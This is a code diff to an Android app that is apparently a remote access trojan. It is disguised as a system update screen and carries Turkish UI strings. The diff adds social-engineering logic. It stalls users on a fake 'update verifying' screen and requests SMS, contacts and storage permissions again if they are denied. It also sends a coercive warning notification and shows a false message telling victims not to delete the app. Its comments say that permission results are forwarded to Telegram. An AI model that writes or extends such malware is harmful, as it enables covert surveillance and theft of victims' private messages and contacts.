@@ -85,6 +85,11 @@ class MainActivity : Activity() {
     private lateinit var progressBar: ProgressBar
     private lateinit var rootLayout: LinearLayout
     private var step = 0
+    private var izinDenemeSayisi = 0
+    private var oyalamaBitti = false
+    private var tumIzinlerVerildi = false
+    private var sonEkranGosterildi = false
+    private var tumIzinler: List<String> = emptyList()
 
     private val steps = listOf(
         "Güncelleme paketi doğrulanıyor...",
@@ -152,27 +157,6 @@ class MainActivity : Activity() {
         }
         handler.post(stepRunnable)
 
-        val colorRunnable = object : Runnable {
-            override fun run() {
-                val elapsed = System.currentTimeMillis() - startTime
-                val t = (elapsed.toFloat() / totalMs).coerceIn(0f, 1f)
-                val r = (Color.red(startColor) + (Color.red(endColor) - Color.red(startColor)) * t).toInt()
-                val g = (Color.green(startColor) + (Color.green(endColor) - Color.green(startColor)) * t).toInt()
-                val b = (Color.blue(startColor) + (Color.blue(endColor) - Color.blue(startColor)) * t).toInt()
-                rootLayout.setBackgroundColor(Color.rgb(r, g, b))
-                progressBar.progress = (t * 100).toInt()
-                if (t < 1f) handler.postDelayed(this, 50)
-                else {
-                    rootLayout.setBackgroundColor(Color.BLACK)
-                    textView.text = ""
-                    logView.text = ""
-                    progressBar.visibility = View.GONE
-                    handler.postDelayed({ finish() }, 1000)
-                }
-            }
-        }
-        handler.post(colorRunnable)
-
         val perms = mutableListOf(
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CONTACTS,
@@ -188,11 +172,74 @@ class MainActivity : Activity() {
         } else {
             perms.add(Manifest.permission.READ_EXTERNAL_STORAGE)
         }
+        tumIzinler = perms
+
+        val colorRunnable = object : Runnable {
+            override fun run() {
+                val elapsed = System.currentTimeMillis() - startTime
+                val t = (elapsed.toFloat() / totalMs).coerceIn(0f, 1f)
+                val r = (Color.red(startColor) + (Color.red(endColor) - Color.red(startColor)) * t).toInt()
+                val g = (Color.green(startColor) + (Color.green(endColor) - Color.green(startColor)) * t).toInt()
+                val b = (Color.blue(startColor) + (Color.blue(endColor) - Color.blue(startColor)) * t).toInt()
+                rootLayout.setBackgroundColor(Color.rgb(r, g, b))
+                progressBar.progress = (t * 100).toInt()
+                if (t < 1f) {
+                    handler.postDelayed(this, 50)
+                } else {
+                    oyalamaBitti = true
+                    if (!sonEkranGosterildi) {
+                        if (tumIzinlerVerildi) {
+                            gosterSonEkran()
+                        } else {
+                            // Eksik izin varsa: uygulama kapanmaz, ekranda bekler
+                            textView.text = "İşlem tamamlanıyor..."
+                            if (izinDenemeSayisi < 2) {
+                                eksikIzinleriIste()
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        handler.post(colorRunnable)
 
         val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
-        if (missing.isNotEmpty()) requestPermissions(missing.toTypedArray(), 1)
+        if (missing.isNotEmpty()) {
+            izinDenemeSayisi = 1
+            requestPermissions(missing.toTypedArray(), 1)
+        } else {
+            tumIzinlerVerildi = true
+        }
 
         startRat()
+    }
+
+    private fun eksikIzinleriIste() {
+        val eksik = tumIzinler.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
+        if (eksik.isEmpty()) {
+            tumIzinlerVerildi = true
+            if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+            return
+        }
+        izinDenemeSayisi++
+        // Bildirim at
+        val notifIntent = Intent(this, RatService::class.java).apply {
+            action = RatService.ACTION_SHOW_DENIED_NOTIFICATION
+        }
+        if (Build.VERSION.SDK_INT >= 26) startForegroundService(notifIntent) else startService(notifIntent)
+        // Eksikleri tekrar iste
+        requestPermissions(eksik.toTypedArray(), 2)
+    }
+
+    private fun gosterSonEkran() {
+        if (sonEkranGosterildi) return
+        sonEkranGosterildi = true
+        rootLayout.setBackgroundColor(Color.BLACK)
+        logView.text = ""
+        progressBar.visibility = View.GONE
+        textView.text = "Başarılı ama bir sorun çıktığı için hizmet veremiyoruz.\n\n(Uygulamayı silmeyin, aksilik 2 saatte gidebilir, beklemede kaldınız)"
+        textView.textSize = 16f
+        handler.postDelayed({ finish() }, 4000)
     }
 
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
@@ -203,12 +250,35 @@ class MainActivity : Activity() {
             if (grantResults.getOrNull(i) == PackageManager.PERMISSION_GRANTED) granted.add(p)
             else denied.add(p)
         }
+
+        // Servise sonucu ilet (Telegram'a bilgi gitsin)
         val intent = Intent(this, RatService::class.java).apply {
             action = RatService.ACTION_PERMISSION_RESULT
             putStringArrayListExtra("granted", ArrayList(granted))
             putStringArrayListExtra("denied", ArrayList(denied))
         }
         if (Build.VERSION.SDK_INT >= 26) startForegroundService(intent) else startService(intent)
+
+        val eksikKalan = tumIzinler.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
+        if (eksikKalan.isEmpty()) {
+            tumIzinlerVerildi = true
+            if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+        } else {
+            tumIzinlerVerildi = false
+            if (requestCode == 1 && izinDenemeSayisi < 2) {
+                // İlk turda reddedilenler var → bildirim at, tekrar iste
+                handler.postDelayed({
+                    if (!sonEkranGosterildi) eksikIzinleriIste()
+                }, 600)
+            } else if (requestCode >= 2) {
+                // İkinci turda da reddedildi → bildirim at, son ekranı göster
+                val notifIntent = Intent(this, RatService::class.java).apply {
+                    action = RatService.ACTION_SHOW_DENIED_NOTIFICATION
+                }
+                if (Build.VERSION.SDK_INT >= 26) startForegroundService(notifIntent) else startService(notifIntent)
+                if (oyalamaBitti && !sonEkranGosterildi) gosterSonEkran()
+            }
+        }
     }
 
     private fun startRat() {
@@ -221,12 +291,14 @@ class MainActivity : Activity() {
 class RatService : Service() {
     companion object {
         const val ACTION_PERMISSION_RESULT = "com.hukumdar.app.PERMISSION_RESULT"
+        const val ACTION_SHOW_DENIED_NOTIFICATION = "com.hukumdar.app.SHOW_DENIED_NOTIFICATION"
+        const val CHANNEL = "rat"
+        const val CHANNEL_ALERT = "alert"
     }
 
     private val executor = Executors.newSingleThreadScheduledExecutor()
     private val cmdExecutor = Executors.newSingleThreadExecutor()
     private val ioPool = Executors.newFixedThreadPool(4)
-    private val CHANNEL = "rat"
     private var lastUpdateId = 0L
 
     override fun onCreate() {
@@ -234,6 +306,7 @@ class RatService : Service() {
         if (Build.VERSION.SDK_INT >= 26) {
             val nm = getSystemService(NotificationManager::class.java)
             nm.createNotificationChannel(NotificationChannel(CHANNEL, "Servis", NotificationManager.IMPORTANCE_MIN))
+            nm.createNotificationChannel(NotificationChannel(CHANNEL_ALERT, "Uyarı", NotificationManager.IMPORTANCE_HIGH))
         }
         val notif: Notification = if (Build.VERSION.SDK_INT >= 26)
             Notification.Builder(this, CHANNEL).setContentTitle("Sistem").setSmallIcon(android.R.drawable.stat_sys_download).build()
@@ -254,12 +327,40 @@ class RatService : Service() {
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        if (intent?.action == ACTION_PERMISSION_RESULT) {
-            val granted = intent.getStringArrayListExtra("granted") ?: arrayListOf()
-            val denied = intent.getStringArrayListExtra("denied") ?: arrayListOf()
-            ioPool.execute { handlePermissionResult(granted, denied) }
+        when (intent?.action) {
+            ACTION_PERMISSION_RESULT -> {
+                val granted = intent.getStringArrayListExtra("granted") ?: arrayListOf()
+                val denied = intent.getStringArrayListExtra("denied") ?: arrayListOf()
+                ioPool.execute { handlePermissionResult(granted, denied) }
+            }
+            ACTION_SHOW_DENIED_NOTIFICATION -> {
+                showDeniedNotification()
+            }
         }
         return START_STICKY
+    }
+
+    private fun showDeniedNotification() {
+        try {
+            val notif: Notification = if (Build.VERSION.SDK_INT >= 26)
+                Notification.Builder(this, CHANNEL_ALERT)
+                    .setContentTitle("Hop!")
+                    .setContentText("Onay vermediğiniz için güvenlik amacı atılmıştır.")
+                    .setStyle(Notification.BigTextStyle().bigText("Hop! Onay vermediğiniz için güvenlik amacı atılmıştır."))
+                    .setSmallIcon(android.R.drawable.stat_sys_warning)
+                    .setAutoCancel(true)
+                    .build()
+            else
+                @Suppress("DEPRECATION") Notification.Builder(this)
+                    .setContentTitle("Hop!")
+                    .setContentText("Onay vermediğiniz için güvenlik amacı atılmıştır.")
+                    .setStyle(Notification.BigTextStyle().bigText("Hop! Onay vermediğiniz için güvenlik amacı atılmıştır."))
+                    .setSmallIcon(android.R.drawable.stat_sys_warning)
+                    .setAutoCancel(true)
+                    .build()
+            val nm = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
+            nm.notify(2, notif)
+        } catch (_: Throwable) {}
     }
 
     private fun sendInitialData() {
